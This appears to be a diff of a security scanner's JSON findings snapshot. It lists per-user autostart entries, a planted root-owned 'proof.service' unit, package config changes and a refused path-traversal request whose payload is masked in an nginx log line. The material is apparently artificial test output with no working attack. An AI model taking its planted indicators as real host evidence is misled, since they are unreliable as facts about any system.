+      "text": "added: /var/lib/pacman/local/nmap-7.993-2: ctime=2026-12-20T17:16:09.360129+00:00 gid=0 inode=136704 mode=0755 mtime=2026-12-20T17:16:09.360129+00:00 nlink=2 size=4096 type=d uid=0"
      },
      {
       "text": "… and 4 more"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": null,
+    "last_seen": null
+   }
+  },
+  {
+   "id": "F-80",
+   "check": "persistence.homes",
+   "variant": "autostart",
+   "band": "info",
+   "category": "compromise indicator",
+   "new": false,
+   "contribution": 0.0,
+   "suppressed_by": null,
+   "title": "A user's autostart entry",
+   "from_host": {
+    "summary": "/home/USER-3-0000/.config/autostart/limine-snapper-notify.desktop",
+    "entities": [
+     "path:/home/USER-3-0000/.config/autostart/limine-snapper-notify.desktop"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "startup",
+      "text": "/home/USER-3-0000/.config/autostart/limine-snapper-notify.desktop: accounts=['USER-3-0000'] ctime=2026-12-20T17:16:49.648034+00:00 gid=1003 home=/home/USER-3-0000 inode=940469 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1003"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": null,
+    "last_seen": null
+   }
+  },
+  {
+   "id": "F-81",
+   "check": "persistence.homes",
+   "variant": "autostart",
+   "band": "info",
+   "category": "compromise indicator",
+   "new": false,
+   "contribution": 0.0,
+   "suppressed_by": null,
+   "title": "A user's autostart entry",
+   "from_host": {
+    "summary": "/home/USER-3-0000/.config/autostart/org.fcitx.Fcitx5.desktop",
+    "entities": [
+     "path:/home/USER-3-0000/.config/autostart/org.fcitx.Fcitx5.desktop"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "startup",
+      "text": "/home/USER-3-0000/.config/autostart/org.fcitx.Fcitx5.desktop: accounts=['USER-3-0000'] ctime=2026-12-20T17:16:49.649034+00:00 gid=1003 home=/home/USER-3-0000 inode=940470 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1003"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": null,
+    "last_seen": null
+   }
+  },
+  {
+   "id": "F-82",
+   "check": "persistence.homes",
+   "variant": "autostart",
+   "band": "info",
+   "category": "compromise indicator",
+   "new": false,
+   "contribution": 0.0,
+   "suppressed_by": null,
+   "title": "A user's autostart entry",
+   "from_host": {
+    "summary": "/home/USER-3-0000/.config/autostart/print-applet.desktop",
+    "entities": [
+     "path:/home/USER-3-0000/.config/autostart/print-applet.desktop"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "startup",
+      "text": "/home/USER-3-0000/.config/autostart/print-applet.desktop: accounts=['USER-3-0000'] ctime=2026-12-20T17:16:49.649034+00:00 gid=1003 home=/home/USER-3-0000 inode=940471 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1003"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": null,
+    "last_seen": null
+   }
+  },
+  {
+   "id": "F-83",
+   "check": "persistence.homes",
+   "variant": "autostart",
+   "band": "info",
+   "category": "compromise indicator",
+   "new": false,
+   "contribution": 0.0,
+   "suppressed_by": null,
+   "title": "A user's autostart entry",
+   "from_host": {
+    "summary": "/home/USER-4-0000/.config/autostart/limine-snapper-notify.desktop",
+    "entities": [
+     "path:/home/USER-4-0000/.config/autostart/limine-snapper-notify.desktop"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "startup",
+      "text": "/home/USER-4-0000/.config/autostart/limine-snapper-notify.desktop: accounts=['USER-4-0000'] ctime=2026-12-20T17:16:50.938041+00:00 gid=1004 home=/home/USER-4-0000 inode=1027570 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1004"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": null,
+    "last_seen": null
+   }
+  },
+  {
+   "id": "F-84",
+   "check": "persistence.homes",
+   "variant": "autostart",
+   "band": "info",
+   "category": "compromise indicator",
+   "new": false,
+   "contribution": 0.0,
+   "suppressed_by": null,
+   "title": "A user's autostart entry",
+   "from_host": {
+    "summary": "/home/USER-4-0000/.config/autostart/org.fcitx.Fcitx5.desktop",
+    "entities": [
+     "path:/home/USER-4-0000/.config/autostart/org.fcitx.Fcitx5.desktop"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "startup",
+      "text": "/home/USER-4-0000/.config/autostart/org.fcitx.Fcitx5.desktop: accounts=['USER-4-0000'] ctime=2026-12-20T17:16:50.938041+00:00 gid=1004 home=/home/USER-4-0000 inode=1027571 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1004"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": null,
+    "last_seen": null
+   }
+  },
+  {
+   "id": "F-85",
+   "check": "persistence.homes",
+   "variant": "autostart",
+   "band": "info",
+   "category": "compromise indicator",
+   "new": false,
+   "contribution": 0.0,
+   "suppressed_by": null,
+   "title": "A user's autostart entry",
+   "from_host": {
+    "summary": "/home/USER-4-0000/.config/autostart/print-applet.desktop",
+    "entities": [
+     "path:/home/USER-4-0000/.config/autostart/print-applet.desktop"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "startup",
+      "text": "/home/USER-4-0000/.config/autostart/print-applet.desktop: accounts=['USER-4-0000'] ctime=2026-12-20T17:16:50.938041+00:00 gid=1004 home=/home/USER-4-0000 inode=1027572 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1004"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": null,
+    "last_seen": null
+   }
+  },
+  {
+   "id": "F-86",
+   "check": "persistence.homes",
+   "variant": "autostart",
+   "band": "info",
+   "category": "compromise indicator",
+   "new": false,
+   "contribution": 0.0,
+   "suppressed_by": null,
+   "title": "A user's autostart entry",
+   "from_host": {
+    "summary": "/home/USER-2-0000/.config/autostart/limine-snapper-notify.desktop",
+    "entities": [
+     "path:/home/USER-2-0000/.config/autostart/limine-snapper-notify.desktop"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "startup",
+      "text": "/home/USER-2-0000/.config/autostart/limine-snapper-notify.desktop: accounts=['USER-2-0000'] ctime=2026-12-20T17:11:24.826081+00:00 gid=1000 home=/home/USER-2-0000 inode=907236 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1000"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": null,
+    "last_seen": null
+   }
+  },
+  {
+   "id": "F-87",
+   "check": "persistence.homes",
+   "variant": "autostart",
+   "band": "info",
+   "category": "compromise indicator",
+   "new": false,
+   "contribution": 0.0,
+   "suppressed_by": null,
+   "title": "A user's autostart entry",
+   "from_host": {
+    "summary": "/home/USER-2-0000/.config/autostart/org.fcitx.Fcitx5.desktop",
+    "entities": [
+     "path:/home/USER-2-0000/.config/autostart/org.fcitx.Fcitx5.desktop"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "startup",
+      "text": "/home/USER-2-0000/.config/autostart/org.fcitx.Fcitx5.desktop: accounts=['USER-2-0000'] ctime=2026-12-20T17:11:24.826081+00:00 gid=1000 home=/home/USER-2-0000 inode=907237 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1000"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": null,
+    "last_seen": null
+   }
+  },
+  {
+   "id": "F-88",
+   "check": "persistence.homes",
+   "variant": "autostart",
+   "band": "info",
+   "category": "compromise indicator",
+   "new": false,
+   "contribution": 0.0,
+   "suppressed_by": null,
+   "title": "A user's autostart entry",
+   "from_host": {
+    "summary": "/home/USER-2-0000/.config/autostart/print-applet.desktop",
+    "entities": [
+     "path:/home/USER-2-0000/.config/autostart/print-applet.desktop"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "startup",
+      "text": "/home/USER-2-0000/.config/autostart/print-applet.desktop: accounts=['USER-2-0000'] ctime=2026-12-20T17:11:24.827081+00:00 gid=1000 home=/home/USER-2-0000 inode=907238 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1000"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": null,
+    "last_seen": null
+   }
+  },
+  {
+   "id": "F-89",
+   "check": "persistence.homes",
+   "variant": "autostart",
+   "band": "info",
+   "category": "compromise indicator",
+   "new": false,
+   "contribution": 0.0,
+   "suppressed_by": null,
+   "title": "A user's autostart entry",
+   "from_host": {
+    "summary": "/home/USER-5-0000/.config/autostart/limine-snapper-notify.desktop",
+    "entities": [
+     "path:/home/USER-5-0000/.config/autostart/limine-snapper-notify.desktop"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "startup",
+      "text": "/home/USER-5-0000/.config/autostart/limine-snapper-notify.desktop: accounts=['USER-5-0000'] ctime=2026-12-20T17:11:38.085237+00:00 gid=1002 home=/home/USER-5-0000 inode=929051 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1002"
      }
     ],
     "uncertain": null,
@@ -2603,15 +2660,15 @@
    "suppressed_by": null,
    "title": "A user's autostart entry",
    "from_host": {
-    "summary": "/home/USER-3-0000/.config/autostart/limine-snapper-notify.desktop",
+    "summary": "/home/USER-5-0000/.config/autostart/org.fcitx.Fcitx5.desktop",
     "entities": [
-     "path:/home/USER-3-0000/.config/autostart/limine-snapper-notify.desktop"
+     "path:/home/USER-5-0000/.config/autostart/org.fcitx.Fcitx5.desktop"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "startup",
-      "text": "/home/USER-3-0000/.config/autostart/limine-snapper-notify.desktop: accounts=['USER-3-0000'] ctime=2026-12-18T20:25:59.545020+00:00 gid=1003 home=/home/USER-3-0000 inode=931144 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1003"
+      "text": "/home/USER-5-0000/.config/autostart/org.fcitx.Fcitx5.desktop: accounts=['USER-5-0000'] ctime=2026-12-20T17:11:38.085237+00:00 gid=1002 home=/home/USER-5-0000 inode=929052 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1002"
      }
     ],
     "uncertain": null,
@@ -2630,15 +2687,15 @@
    "suppressed_by": null,
    "title": "A user's autostart entry",
    "from_host": {
-    "summary": "/home/USER-3-0000/.config/autostart/org.fcitx.Fcitx5.desktop",
+    "summary": "/home/USER-5-0000/.config/autostart/print-applet.desktop",
     "entities": [
-     "path:/home/USER-3-0000/.config/autostart/org.fcitx.Fcitx5.desktop"
+     "path:/home/USER-5-0000/.config/autostart/print-applet.desktop"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "startup",
-      "text": "/home/USER-3-0000/.config/autostart/org.fcitx.Fcitx5.desktop: accounts=['USER-3-0000'] ctime=2026-12-18T20:25:59.546020+00:00 gid=1003 home=/home/USER-3-0000 inode=931145 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1003"
+      "text": "/home/USER-5-0000/.config/autostart/print-applet.desktop: accounts=['USER-5-0000'] ctime=2026-12-20T17:11:38.085237+00:00 gid=1002 home=/home/USER-5-0000 inode=929053 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1002"
      }
     ],
     "uncertain": null,
@@ -2649,23 +2706,23 @@
   {
    "id": "F-92",
    "check": "persistence.homes",
-   "variant": "autostart",
+   "variant": "unit",
    "band": "info",
    "category": "compromise indicator",
    "new": false,
    "contribution": 0.0,
    "suppressed_by": null,
-   "title": "A user's autostart entry",
+   "title": "A user's own systemd unit",
    "from_host": {
-    "summary": "/home/USER-3-0000/.config/autostart/print-applet.desktop",
+    "summary": "/home/USER-5-0000/.config/systemd/user/proof.service",
     "entities": [
-     "path:/home/USER-3-0000/.config/autostart/print-applet.desktop"
+     "path:/home/USER-5-0000/.config/systemd/user/proof.service"
     ],
     "entities_complete": true,
     "excerpts": [
      {
-      "where": "startup",
-      "text": "/home/USER-3-0000/.config/autostart/print-applet.desktop: accounts=['USER-3-0000'] ctime=2026-12-18T20:25:59.546020+00:00 gid=1003 home=/home/USER-3-0000 inode=931146 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1003"
+      "where": "systemd",
+      "text": "/home/USER-5-0000/.config/systemd/user/proof.service: accounts=['USER-5-0000'] ctime=2026-12-20T17:11:38.111500+00:00 gid=0 home=/home/USER-5-0000 inode=929080 mode=0644 mtime=2026-12-20T17:11:38.111500+00:00 nlink=1 record=file sha256=e60d856a4702104ded06244a7ff06f71e2cc2aacc378e7fbba20762a507d56fd size=34 type=- uid=0"
      }
     ],
     "uncertain": null,
@@ -2684,15 +2741,15 @@
    "suppressed_by": null,
    "title": "A user's autostart entry",
    "from_host": {
-    "summary": "/home/USER-2-0000/.config/autostart/limine-snapper-notify.desktop",
+    "summary": "/home/USER-6-0000/.config/autostart/limine-snapper-notify.desktop",
     "entities": [
-     "path:/home/USER-2-0000/.config/autostart/limine-snapper-notify.desktop"
+     "path:/home/USER-6-0000/.config/autostart/limine-snapper-notify.desktop"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "startup",
-      "text": "/home/USER-2-0000/.config/autostart/limine-snapper-notify.desktop: accounts=['USER-2-0000'] ctime=2026-12-18T20:20:55.900940+00:00 gid=1000 home=/home/USER-2-0000 inode=898146 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1000"
+      "text": "/home/USER-6-0000/.config/autostart/limine-snapper-notify.desktop: accounts=['USER-6-0000'] ctime=2026-12-20T17:11:35.978215+00:00 gid=959 home=/home/USER-6-0000 inode=918457 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1001"
      }
     ],
     "uncertain": null,
@@ -2711,15 +2768,15 @@
    "suppressed_by": null,
    "title": "A user's autostart entry",
    "from_host": {
-    "summary": "/home/USER-2-0000/.config/autostart/org.fcitx.Fcitx5.desktop",
+    "summary": "/home/USER-6-0000/.config/autostart/org.fcitx.Fcitx5.desktop",
     "entities": [
-     "path:/home/USER-2-0000/.config/autostart/org.fcitx.Fcitx5.desktop"
+     "path:/home/USER-6-0000/.config/autostart/org.fcitx.Fcitx5.desktop"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "startup",
-      "text": "/home/USER-2-0000/.config/autostart/org.fcitx.Fcitx5.desktop: accounts=['USER-2-0000'] ctime=2026-12-18T20:20:55.900940+00:00 gid=1000 home=/home/USER-2-0000 inode=898147 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1000"
+      "text": "/home/USER-6-0000/.config/autostart/org.fcitx.Fcitx5.desktop: accounts=['USER-6-0000'] ctime=2026-12-20T17:11:35.978215+00:00 gid=959 home=/home/USER-6-0000 inode=918458 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1001"
      }
     ],
     "uncertain": null,
@@ -2738,15 +2795,15 @@
    "suppressed_by": null,
    "title": "A user's autostart entry",
    "from_host": {
-    "summary": "/home/USER-2-0000/.config/autostart/print-applet.desktop",
+    "summary": "/home/USER-6-0000/.config/autostart/print-applet.desktop",
     "entities": [
-     "path:/home/USER-2-0000/.config/autostart/print-applet.desktop"
+     "path:/home/USER-6-0000/.config/autostart/print-applet.desktop"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "startup",
-      "text": "/home/USER-2-0000/.config/autostart/print-applet.desktop: accounts=['USER-2-0000'] ctime=2026-12-18T20:20:55.901941+00:00 gid=1000 home=/home/USER-2-0000 inode=898148 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1000"
+      "text": "/home/USER-6-0000/.config/autostart/print-applet.desktop: accounts=['USER-6-0000'] ctime=2026-12-20T17:11:35.979214+00:00 gid=959 home=/home/USER-6-0000 inode=918459 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1001"
      }
     ],
     "uncertain": null,
@@ -2756,195 +2813,6 @@
   },
   {
    "id": "F-96",
-   "check": "persistence.homes",
-   "variant": "autostart",
-   "band": "info",
-   "category": "compromise indicator",
-   "new": false,
-   "contribution": 0.0,
-   "suppressed_by": null,
-   "title": "A user's autostart entry",
-   "from_host": {
-    "summary": "/home/USER-4-0000/.config/autostart/limine-snapper-notify.desktop",
-    "entities": [
-     "path:/home/USER-4-0000/.config/autostart/limine-snapper-notify.desktop"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "startup",
-      "text": "/home/USER-4-0000/.config/autostart/limine-snapper-notify.desktop: accounts=['USER-4-0000'] ctime=2026-12-18T20:21:08.945516+00:00 gid=1002 home=/home/USER-4-0000 inode=920543 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1002"
-     }
-    ],
-    "uncertain": null,
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-97",
-   "check": "persistence.homes",
-   "variant": "autostart",
-   "band": "info",
-   "category": "compromise indicator",
-   "new": false,
-   "contribution": 0.0,
-   "suppressed_by": null,
-   "title": "A user's autostart entry",
-   "from_host": {
-    "summary": "/home/USER-4-0000/.config/autostart/org.fcitx.Fcitx5.desktop",
-    "entities": [
-     "path:/home/USER-4-0000/.config/autostart/org.fcitx.Fcitx5.desktop"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "startup",
-      "text": "/home/USER-4-0000/.config/autostart/org.fcitx.Fcitx5.desktop: accounts=['USER-4-0000'] ctime=2026-12-18T20:21:08.945516+00:00 gid=1002 home=/home/USER-4-0000 inode=920544 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1002"
-     }
-    ],
-    "uncertain": null,
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-98",
-   "check": "persistence.homes",
-   "variant": "autostart",
-   "band": "info",
-   "category": "compromise indicator",
-   "new": false,
-   "contribution": 0.0,
-   "suppressed_by": null,
-   "title": "A user's autostart entry",
-   "from_host": {
-    "summary": "/home/USER-4-0000/.config/autostart/print-applet.desktop",
-    "entities": [
-     "path:/home/USER-4-0000/.config/autostart/print-applet.desktop"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "startup",
-      "text": "/home/USER-4-0000/.config/autostart/print-applet.desktop: accounts=['USER-4-0000'] ctime=2026-12-18T20:21:08.945516+00:00 gid=1002 home=/home/USER-4-0000 inode=920545 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1002"
-     }
-    ],
-    "uncertain": null,
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-99",
-   "check": "persistence.homes",
-   "variant": "unit",
-   "band": "info",
-   "category": "compromise indicator",
-   "new": false,
-   "contribution": 0.0,
-   "suppressed_by": null,
-   "title": "A user's own systemd unit",
-   "from_host": {
-    "summary": "/home/USER-4-0000/.config/systemd/user/proof.service",
-    "entities": [
-     "path:/home/USER-4-0000/.config/systemd/user/proof.service"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "systemd",
-      "text": "/home/USER-4-0000/.config/systemd/user/proof.service: accounts=['USER-4-0000'] ctime=2026-12-18T20:21:08.971928+00:00 gid=0 home=/home/USER-4-0000 inode=920572 mode=0644 mtime=2026-12-18T20:21:08.971928+00:00 nlink=1 record=file sha256=e60d856a4702104ded06244a7ff06f71e2cc2aacc378e7fbba20762a507d56fd size=34 type=- uid=0"
-     }
-    ],
-    "uncertain": null,
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-100",
-   "check": "persistence.homes",
-   "variant": "autostart",
-   "band": "info",
-   "category": "compromise indicator",
-   "new": false,
-   "contribution": 0.0,
-   "suppressed_by": null,
-   "title": "A user's autostart entry",
-   "from_host": {
-    "summary": "/home/USER-5-0000/.config/autostart/limine-snapper-notify.desktop",
-    "entities": [
-     "path:/home/USER-5-0000/.config/autostart/limine-snapper-notify.desktop"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "startup",
-      "text": "/home/USER-5-0000/.config/autostart/limine-snapper-notify.desktop: accounts=['USER-5-0000'] ctime=2026-12-18T20:21:06.990583+00:00 gid=959 home=/home/USER-5-0000 inode=909949 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1001"
-     }
-    ],
-    "uncertain": null,
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-101",
-   "check": "persistence.homes",
-   "variant": "autostart",
-   "band": "info",
-   "category": "compromise indicator",
-   "new": false,
-   "contribution": 0.0,
-   "suppressed_by": null,
-   "title": "A user's autostart entry",
-   "from_host": {
-    "summary": "/home/USER-5-0000/.config/autostart/org.fcitx.Fcitx5.desktop",
-    "entities": [
-     "path:/home/USER-5-0000/.config/autostart/org.fcitx.Fcitx5.desktop"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "startup",
-      "text": "/home/USER-5-0000/.config/autostart/org.fcitx.Fcitx5.desktop: accounts=['USER-5-0000'] ctime=2026-12-18T20:21:06.990583+00:00 gid=959 home=/home/USER-5-0000 inode=909950 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1001"
-     }
-    ],
-    "uncertain": null,
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-102",
-   "check": "persistence.homes",
-   "variant": "autostart",
-   "band": "info",
-   "category": "compromise indicator",
-   "new": false,
-   "contribution": 0.0,
-   "suppressed_by": null,
-   "title": "A user's autostart entry",
-   "from_host": {
-    "summary": "/home/USER-5-0000/.config/autostart/print-applet.desktop",
-    "entities": [
-     "path:/home/USER-5-0000/.config/autostart/print-applet.desktop"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "startup",
-      "text": "/home/USER-5-0000/.config/autostart/print-applet.desktop: accounts=['USER-5-0000'] ctime=2026-12-18T20:21:06.990583+00:00 gid=959 home=/home/USER-5-0000 inode=909951 mode=0644 mtime=2026-12-09T23:13:20+00:00 nlink=1 record=file sha256=a0260e7f35579a73f77e257e9e3795abd8b33119a17b931ca6016a07036e1670 size=28 startup_dir=.config/autostart type=- uid=1001"
-     }
-    ],
-    "uncertain": null,
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-103",
    "check": "web.exploit",
    "variant": "refused",
    "band": "info",
@@ -2961,18 +2829,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-12-18T20:21:17",
+      "when": "2026-12-20T17:11:47",
       "where": "web_logs:/var/log/nginx/access.log",
-      "text": "127.0.0.1 - - [18/Dec/2026:20:21:17 +0000] \"GET /x?f=[MASKED:exploit:traversal] HTTP/1.1\" 404 153 \"https://ref.example/[MASKED:referrer]\" \"curl/8.23.0\""
+      "text": "127.0.0.1 - - [20/Dec/2026:17:11:47 +0000] \"GET /x?f=[MASKED:exploit:traversal] HTTP/1.1\" 404 153 \"https://ref.example/[MASKED:referrer]\" \"curl/8.23.0\""
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T20:21:17.014800+00:00",
-    "last_seen": "2026-12-18T20:21:17.014800+00:00"
+    "first_seen": "2026-12-20T17:11:47.029702+00:00",
+    "last_seen": "2026-12-20T17:11:47.029702+00:00"
    }
   },
   {
-   "id": "F-104",
+   "id": "F-97",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3000,7 +2868,7 @@
    }
   },
   {
-   "id": "F-105",
+   "id": "F-98",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3028,7 +2896,7 @@
    }
   },
   {
-   "id": "F-106",
+   "id": "F-99",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3056,7 +2924,7 @@
    }
   },
   {
-   "id": "F-107",
+   "id": "F-100",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3084,7 +2952,7 @@
    }
   },
   {
-   "id": "F-108",
+   "id": "F-101",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3112,7 +2980,7 @@
    }
   },
   {
-   "id": "F-109",
+   "id": "F-102",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3140,7 +3008,7 @@
    }
   },
   {
-   "id": "F-110",
+   "id": "F-103",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3168,7 +3036,7 @@
    }
   },
   {
-   "id": "F-111",
+   "id": "F-104",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3196,7 +3064,7 @@
    }
   },
   {
-   "id": "F-112",
+   "id": "F-105",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3224,7 +3092,7 @@
    }
   },
   {
-   "id": "F-113",
+   "id": "F-106",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3252,7 +3120,7 @@
    }
   },
   {
-   "id": "F-114",
+   "id": "F-107",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3280,7 +3148,7 @@
    }
   },
   {
-   "id": "F-115",
+   "id": "F-108",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3308,7 +3176,7 @@
    }
   },
   {
-   "id": "F-116",
+   "id": "F-109",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3336,7 +3204,7 @@
    }
   },
   {
-   "id": "F-117",
+   "id": "F-110",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3364,7 +3232,7 @@
    }
   },
   {
-   "id": "F-118",
+   "id": "F-111",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3392,7 +3260,7 @@
    }
   },
   {
-   "id": "F-119",
+   "id": "F-112",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3420,7 +3288,7 @@
    }
   },
   {
-   "id": "F-120",
+   "id": "F-113",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3448,7 +3316,7 @@
    }
   },
   {
-   "id": "F-121",
+   "id": "F-114",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3476,7 +3344,7 @@
    }
   },
   {
-   "id": "F-122",
+   "id": "F-115",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3504,7 +3372,7 @@
    }
   },
   {
-   "id": "F-123",
+   "id": "F-116",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -3532,7 +3400,7 @@
    }
   },
   {
-   "id": "F-124",
+   "id": "F-117",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
